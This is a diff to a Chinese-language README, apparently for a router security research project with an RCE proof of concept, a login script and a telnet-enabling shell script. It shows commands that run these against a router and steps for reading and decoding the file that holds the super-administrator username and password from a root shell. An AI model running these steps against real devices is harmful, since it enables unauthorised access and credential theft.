@@ -86,13 +86,13 @@ python3 poc/rce.py http://192.168.1.1 'uname -a'
 ### Web 登录
 
 ```bash
-python3 poc/login.py http://192.168.1.1 --username admin
+python3 poc/login.py http://192.168.1.1 --username '<web-user>'
 ```
 
 脚本会交互式询问密码，也可以使用环境变量：
 
 ```bash
-ROUTER_PASS='<your-web-password>' python3 poc/login.py http://192.168.1.1 --username admin
+ROUTER_PASS='<your-web-password>' python3 poc/login.py http://192.168.1.1 --username '<web-user>'
 ```
 
 ### 开启 telnet
@@ -117,9 +117,9 @@ TELNET_KEY='<your-device-key>' ./scripts/target_shell.sh 192.168.1.1
 
 如果端口 23 已关闭且没有提供 `TELNET_KEY`，脚本会退出；可以先通过 Web 界面、RCE 或其他方式开启 telnet，再重新执行。
 
-### 获取超级管理员密码
+### 获取 Web 账号配置
 
-在 root shell 中，Web 超级管理员凭据位于：
+在 root shell 中，Web 账号配置位于：
 
 ```text
 /var/InternetGatewayDevice/DeviceInfo/X_FH_Account/X_FH_WebUserInfo/property.conf
@@ -137,7 +137,7 @@ cat /var/InternetGatewayDevice/DeviceInfo/X_FH_Account/X_FH_WebUserInfo/property
 echo '<粘贴 base64 输出>' | base64 -d | strings -a
 ```
 
-输出中会出现 `WebSuperUsername`、`WebSuperPassword` 等字段，密码位于对应字段附近。也可以直接把文件用其他方式传出后再解析。
+输出中会出现 `WebSuperUsername`、`WebSuperPassword`、`WebUsername`、`WebPassword` 等字段，密码位于对应字段附近。`WebSuper*` 是维护账号，`WebUsername` / `WebPassword` 是登录页使用的用户账号。
 
 读取该文件需要 root 权限；预认证 `get_web_config` 只返回会话和基础信息，不包含该文件内容。
 
